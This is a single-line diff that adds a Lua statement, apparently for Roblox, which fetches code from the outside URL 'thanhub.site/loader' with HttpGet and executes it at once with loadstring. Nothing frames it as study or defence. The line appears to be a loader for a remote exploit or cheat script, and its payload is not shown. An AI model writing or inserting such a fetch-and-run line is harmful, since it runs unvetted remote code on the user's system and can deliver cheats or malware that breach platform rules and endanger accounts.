@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://thanhub.site/loader"))()
